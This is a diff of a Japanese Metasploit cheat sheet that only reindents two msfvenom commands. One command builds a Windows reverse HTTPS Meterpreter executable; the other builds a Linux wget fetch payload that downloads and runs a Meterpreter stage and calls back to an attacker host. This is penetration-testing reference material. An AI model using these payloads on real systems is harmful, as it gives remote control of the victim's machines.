@@ -32,8 +32,8 @@ PrependSetuid=True #Use this to create a shellcode that will execute something w
 Metasploit 6.5では、staged および stageless の reverse HTTP(S) Meterpreter payload に `MALLEABLEC2` オプションが追加されました。profile によって、URI、user agent、request/response headers、connection-ID の配置、サポートされる body encoding/wrapper を変更できます。生成された payload とその handler の両方で、**同じローカル profile** を読み込む必要があります。staged payload の Meterpreter stage に対する初回リクエストはシェーピングされないため、初回リクエストも profile に一致させる必要がある場合は、`windows/x64/meterpreter_reverse_https` などの stageless payload を優先してください。<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 一致するhandlerを、同一のpayloadとprofileで設定します。<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ Fetch payloads は、利用可能な target utility に基盤となる native pa
 たとえば、port 8080 から x64 Meterpreter payload を取得し、port 4444 で接続を戻す Linux `wget` command を生成します。<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 同じ設定で **fetch handler** を起動します。生成された ELF をホストし、提供された Meterpreter payload 用の handler も起動します：<sup>[[2]](#references)</sup>
 ```text
